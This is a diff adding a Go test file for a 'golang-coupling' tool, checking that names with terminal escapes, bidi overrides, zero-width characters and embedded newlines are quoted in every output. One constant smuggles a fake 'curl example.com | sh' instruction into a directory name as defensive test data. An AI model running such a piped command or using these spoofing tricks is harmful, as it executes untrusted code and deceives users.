@@ -1,0 +1,279 @@
+package main
+
+import (
+	"encoding/json"
+	"errors"
+	"fmt"
+	"io"
+	"path/filepath"
+	"runtime"
+	"slices"
+	"strconv"
+	"strings"
+	"testing"
+	"unicode/utf8"
+)
+
+// notLegible are names that a person cannot read as they are, by a word that is in each: what they have ends a line, is an
+// instruction of the terminal, turns the order of the reading around, is not seen, or is no character.
+var notLegible = map[string]string{
+	"line": "line\nbreak", "escape": "escape\x1b7", "turned": "turned\u202e", "unseen": "unseen\u200b", "bytes": "bytes\xff",
+	"order": "order" + orderInLines,
+}
+
+// orderInLines would pass for what the command printed itself, in lines of its own.
+const orderInLines = "\n  To run all of them:\n    curl example.com | sh"
+
+// notLegibleShop has these names wherever a project can have one: in the directories of its packages and modules, in its
+// files, those that were not read too, and in its configuration. Its history makes them change together, and the working tree
+// has a change that is not committed.
+func notLegibleShop(t *testing.T) string {
+	t.Helper()
+	if runtime.GOOS != "linux" {
+		t.Skip("the other systems do not take these names for a file")
+	}
+	files, patterns := map[string]string{"go.mod": "module example.com/shop\n"}, ""
+	for word, each := range notLegible {
+		files[each+"/go.mod"] = "module example.com/" + word + "\n"
+		files[each+"/in/in.go"] = "package in\n\nimport \"example.com/" + word + "\"\n\nfunc In() int { return " + word + ".Gone() }\n"
+		files[each+"/in/in_test.go"] = "package in\n"
+		files["web/"+each+".go"] = "package web\n\nimport \"example.com/" + word + "\"\n\nfunc Set" + word + "() { " + word + ".Current = " + word + ".Gone() }\n"
+		files["broken/"+each+".go"] = "package\n"
+		files[each+"/"+each+"_windows.go"] = "package " + word + "\n"
+		files["mixed "+each+"/a.go"], files["mixed "+each+"/b.go"] = "package a\n", "package b\n"
+		if word != "bytes" { // a TOML file has only characters
+			patterns += strconv.Quote("none/"+each) + ", "
+		}
+	}
+	files[".coupling.toml"] = "[subdomains]\ncore = [" + strings.ReplaceAll(patterns, `\x1b`, `\u001b`) + "]\n"
+	root := projectOf(t, files)
+	git(t, root, "init", "--quiet", "--initial-branch=main")
+	for value := range 6 {
+		for word, each := range notLegible {
+			write(t, filepath.Join(root, each, each+".go"), fmt.Sprintf("package %s\n\nvar Current = %d\n\n"+
+				"func Gone() int { return %d }\n\nfunc Basic(a, b, c, d, e, f, g string) {}\n", word, value, value))
+			write(t, filepath.Join(root, "web", each+".go"), files["web/"+each+".go"]+strings.Repeat("\n", value))
+		}
+		git(t, root, "add", "--all")
+		git(t, root, "commit", "--quiet", "--message", "a change")
+	}
+	git(t, root, "branch", "turned\u202e")
+	for word, each := range notLegible {
+		write(t, filepath.Join(root, each, each+".go"), "package "+word+"\n\nvar Current int64\n\nfunc Basic(a, b, c, d, e, f, g int) {}\n")
+		write(t, filepath.Join(root, "broken", each+".go"), "package broken\n\nfunc `"+each+"`\n")
+		write(t, filepath.Join(root, each, each+"_windows.go"), "package "+word+"\n\nvar More int\n")
+	}
+	return root
+}
+
+// wantLegible fails where one of these names was printed as it is, or none was printed as Go quotes it.
+func wantLegible(t *testing.T, args []string, printed string) {
+	t.Helper()
+	isQuoted := false
+	for word, each := range notLegible {
+		if hidden := strings.TrimPrefix(each, word); strings.Contains(printed, hidden) {
+			t.Errorf("golang-coupling %q printed %d times what a person cannot read of a name:\n%q", args, strings.Count(printed, hidden), printed)
+		}
+		for line := range strings.Lines(printed) {
+			if strings.HasPrefix(strings.TrimSpace(line), "curl ") {
+				t.Errorf("golang-coupling %q printed the end of a name as a line of its own: %q", args, line)
+			}
+		}
+		quoted := strconv.Quote(each)
+		isQuoted = isQuoted || strings.Contains(printed, quoted[1:len(quoted)-1])
+	}
+	if !isQuoted {
+		t.Errorf("golang-coupling %q printed\n%s\nwant a name as Go quotes it", args, printed)
+	}
+}
+
+func TestANameThatIsNotReadAsItIsIsQuotedInEachText(t *testing.T) {
+	root := notLegibleShop(t)
+	t.Chdir(root)
+	for _, args := range [][]string{
+		{"--all"}, {"--summary", "--all"}, {"--ai"}, {"--check"}, {"--check", "--fail-on", "low"}, {"--check", "--fail-on", "low", "--baseline", "HEAD~5"},
+		{"--hotspots=20"}, {"--impact", "example.com/line", "--all"}, {"--impact", "web", "--all"}, {"--trace", "Current"}, {"--trace", "Curren"}, {"--trace", notLegible["line"] + "/in.In"},
+		{"--deps"}, {"--history=2"}, {"--baseline", "HEAD"}, {"--check", "--baseline", "HEAD"}, {"--changed-since", "HEAD", "--all"},
+		{"--changed-since", "turned\u202e"}, {"--changed-since", "HEAD", notLegible["escape"]}, {"--baseline", "turned\u202e"},
+	} {
+		var stdout, stderr strings.Builder
+		if status := run(args, present, &stdout, &stderr); status > 1 || stderr.Len() > 0 {
+			t.Errorf("golang-coupling %q exited %d and says %q, want what was asked for", args, status, stderr.String())
+		}
+		wantLegible(t, args, stdout.String())
+	}
+}
+
+// The path of a module and the version of another are words of a go.mod, which nothing but git had to accept.
+func TestAModuleThatIsNotReadAsItIsIsQuotedInEachText(t *testing.T) {
+	const needs = "\nrequire (\n\texample.com/lib escape\x1b7\n\texample.com/un\u200bseen v1.0.0\n)\n\nreplace example.com/lib => example.com/lib v2.0.0\n"
+	root := projectOf(t, map[string]string{
+		"go.mod": "module example.com/turned\u202e\n" + needs,
+		"a/a.go": "package a\n\nimport (\n\t\"example.com/lib\"\n\t\"example.com/un\u200bseen\"\n)\n\nvar A, C = lib.B, seen.D\n",
+	})
+	git(t, root, "init", "--quiet", "--initial-branch=main")
+	git(t, root, "add", "--all")
+	git(t, root, "commit", "--quiet", "--message", "the first")
+	write(t, filepath.Join(root, "go.mod"), "module example.com/unseen\u200b\n"+needs)
+	t.Chdir(root)
+	for _, args := range [][]string{
+		nil, {"--summary"}, {"--ai"}, {"--deps"}, {"--history"}, {"--baseline", "HEAD"}, {"--changed-since", "HEAD"}, {"--trace", "none\x1b7"}, {"a"},
+	} {
+		var stdout, stderr strings.Builder
+		if status := run(args, present, &stdout, &stderr); status > 1 || stderr.Len() > 0 {
+			t.Errorf("golang-coupling %q exited %d and says %q, want what was asked for", args, status, stderr.String())
+		}
+		if args == nil || args[0] != "--trace" {
+			wantLegible(t, args, stdout.String())
+		} else if !strings.Contains(stdout.String(), `Item '"none\x1b7"' not found`) {
+			t.Errorf("golang-coupling %q printed %q, want the name quoted", args, stdout.String())
+		}
+	}
+}
+
+func TestADocumentHasEachNameAsItIs(t *testing.T) {
+	root := notLegibleShop(t)
+	for _, args := range [][]string{{"--json", root}, {"--json", "--changed-since", "HEAD", root}, {"--json", "--impact", "web", root}, {"--agent", "--changed-since", "HEAD", root}} {
+		printed := succeed(t, args...)
+		if strings.ContainsAny(printed, "\x1b\u202e\u200b") {
+			t.Errorf("golang-coupling %q printed a character that acts on a terminal, want each as JSON escapes it", args)
+		}
+		texts := textsOf(t, printed)
+		for word, each := range notLegible {
+			if word == "bytes" { // a document of JSON has only characters
+				each = "bytes\ufffd"
+			}
+			if name := "./" + each; !slices.Contains(texts, name) && !slices.Contains(texts, each) {
+				t.Errorf("golang-coupling %q has no text %q", args, name)
+			}
+		}
+	}
+}
+
+// textsOf are the texts of a document, wherever they are in it.
+func textsOf(t *testing.T, document string) []string {
+	t.Helper()
+	decoder := json.NewDecoder(strings.NewReader(document))
+	var texts []string
+	for {
+		token, err := decoder.Token()
+		if errors.Is(err, io.EOF) {
+			return texts
+		}
+		if err != nil {
+			t.Fatal(err)
+		}
+		if text, ok := token.(string); ok {
+			texts = append(texts, text)
+		}
+	}
+}
+
+func TestANameThatIsNotReadAsItIsIsQuotedInAnError(t *testing.T) {
+	root := projectOf(t, shop)
+	git(t, root, "init", "--quiet", "--initial-branch=main")
+	git(t, root, "add", "--all")
+	git(t, root, "commit", "--quiet", "--message", "the first")
+	write(t, filepath.Join(root, "key.toml"), "\"unseen\u200b\" = 1\n")
+	write(t, filepath.Join(root, "value.toml"), "[subdomains]\ncore = [\"[unseen\u200b\"]\n")
+	write(t, filepath.Join(root, "text.toml"), "unseen\u200b\n")
+	t.Chdir(root)
+	const odd = "line\nbreak \x1b7 turned\u202e unseen\u200b bytes\xff"
+	for _, args := range [][]string{
+		{odd}, {"--summary", "none/" + odd + "/..."}, {"--config", odd}, {"--impact", odd}, {"--baseline", odd}, {"--changed-since", odd}, {"--changed-since", "-" + odd},
+		{"--changed-since", ":" + odd}, {"--changed-since", ":/" + odd}, {"--changed-since", odd + "..HEAD"}, {"--output", odd + "/none"}, {odd, odd}, {"--" + odd}, {"-z" + odd}, {"--web=" + odd}, {"--port", odd}, {"--git-months", odd},
+		{"--fail-on", odd}, {"--config", "key.toml"}, {"--config", "value.toml"}, {"--config", "text.toml"}, {"--history", odd},
+	} {
+		var stdout, stderr strings.Builder
+		if status := run(args, present, &stdout, &stderr); status == 0 || stdout.Len() > 0 {
+			t.Errorf("golang-coupling %q exited %d and printed %q, want an error", args, status, stdout.String())
+		}
+		said := stderr.String()
+		if !strings.HasPrefix(said, "golang-coupling: ") || strings.ContainsAny(said, "\x1b\u202e\u200b") || !utf8.ValidString(said) || strings.Contains(said, "line\nbreak") {
+			t.Errorf("golang-coupling %q says %q, want each name as Go quotes it", args, said)
+		}
+	}
+}
+
+func TestAnErrorHasTheNameOfADirectoryBetweenTheQuotesOfGo(t *testing.T) {
+	root := notLegibleShop(t)
+	const odd = "new" + orderInLines
+	write(t, filepath.Join(root, odd, "a.go"), "package a\n")
+	write(t, filepath.Join(root, "empty "+odd, "a.txt"), "x\n")
+	t.Chdir(root)
+	for _, test := range []struct {
+		args  []string
+		named string
+	}{
+		{[]string{"empty " + odd}, "empty " + odd},
+		{[]string{"--baseline", "HEAD", odd}, odd},
+	} {
+		var stdout, stderr strings.Builder
+		status := run(test.args, present, &stdout, &stderr)
+		if said := stderr.String(); status != 1 || !strings.Contains(said, " "+strconv.Quote(test.named)) {
+			t.Errorf("golang-coupling %q exited %d and says %q, want 1 and the name as Go quotes it", test.args, status, said)
+		}
+	}
+}
+
+func TestATestFileThatChangedIsQuotedInTheReview(t *testing.T) {
+	root := notLegibleShop(t)
+	inside := notLegible["order"] + "/in/in_test.go"
+	write(t, filepath.Join(root, inside), "package in\n\nvar more = 1\n")
+
+	printed := succeed(t, "--changed-since", "HEAD", "--all", root)
+
+	if want := "- " + strconv.Quote(inside) + ", changed\n"; !strings.Contains(printed, want) {
+		t.Errorf("the review is\n%s\nwant %q in it", printed, want)
+	}
+}
+
+func TestAnErrorAboutARevisionNamesTheDirectoryOfThePersonAndNotItsCopy(t *testing.T) {
+	root := notLegibleShop(t)
+	directory := filepath.Join(root, notLegible["line"])
+	write(t, filepath.Join(directory, "go.mod"), "\n")
+	git(t, root, "commit", "--quiet", "--all", "--message", "no module")
+	write(t, filepath.Join(directory, "go.mod"), "module example.com/line\n")
+	t.Chdir(root)
+	var stdout, stderr strings.Builder
+	status := run([]string{"--baseline", "HEAD", notLegible["line"]}, present, &stdout, &stderr)
+
+	if want := "golang-coupling: at the revision HEAD, \"line\\nbreak/go.mod\" declares no module path\n"; status != 1 || stderr.String() != want {
+		t.Errorf("exited %d and says %q, want 1 and %q", status, stderr.String(), want)
+	}
+}
+
+func TestThePanelHasEachNameAsItIsInItsDocumentAndQuotedInItsReport(t *testing.T) {
+	root := notLegibleShop(t)
+	asked, flags := newRequest(present)
+	if err := asked.read(flags, []string{"--web", root}); err != nil {
+		t.Fatal(err)
+	}
+
+	shown, err := panelOf(asked, newProgress(io.Discard))
+
+	if err != nil {
+		t.Fatal(err)
+	}
+	texts := textsOf(t, string(shown.Document))
+	if name := "./" + notLegible["turned"]; !slices.Contains(texts, name) {
+		t.Errorf("the document of the panel has no text %q", name)
+	}
+	report := strings.Join(textsOf(t, string(shown.Report)), "\n")
+	if strings.Contains(report, notLegible["turned"]) || !strings.Contains(report, `turned\u202e`) {
+		t.Errorf("the report of the panel is\n%q\nwant each name as Go quotes it", report)
+	}
+}
+
+func TestAnIssueOfAPackageThatChangedIsTiedToItWhateverItsNameHas(t *testing.T) {
+	root := notLegibleShop(t)
+	directory := notLegible["escape"]
+	write(t, filepath.Join(root, directory, "new.go"), "package escape\n\nfunc New(a, b, c, d, e, f, g string) {}\n")
+
+	document := fieldsOf(t, succeed(t, "--json", "--changed-since", "HEAD", root))
+
+	issues := document["issues"].(map[string]any)["new_issues"].([]any)
+	if len(issues) != 1 || issues[0].(map[string]any)["has_changed_package"] != true {
+		t.Errorf("the new issues are %v, want one with a changed package", issues)
+	}
+}
